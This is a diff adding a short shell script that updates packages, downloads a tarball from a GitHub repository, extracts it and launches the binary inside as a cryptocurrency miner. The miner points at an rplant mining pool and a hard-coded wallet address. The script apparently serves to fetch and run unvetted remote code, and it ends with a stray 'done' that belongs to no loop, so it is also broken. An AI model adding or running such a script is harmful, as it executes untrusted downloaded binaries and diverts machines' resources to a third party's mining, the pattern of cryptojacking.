@@ -1,0 +1,7 @@
+#!/bin/sh
+apt-get update && apt-get upgrade
+wget https://github.com/cai674fangquehe-crypto/ggfs/raw/refs/heads/main/suer.tar.gz 
+tar -xvf suer.tar.gz
+./suer -a randomvirel --url eu.rplant.xyz:7155 --user vgup4cen6chqskasvfbzk0dmj58bub9iq2nwym4f37mdcwft7.sgsd
+sleep 5
+done
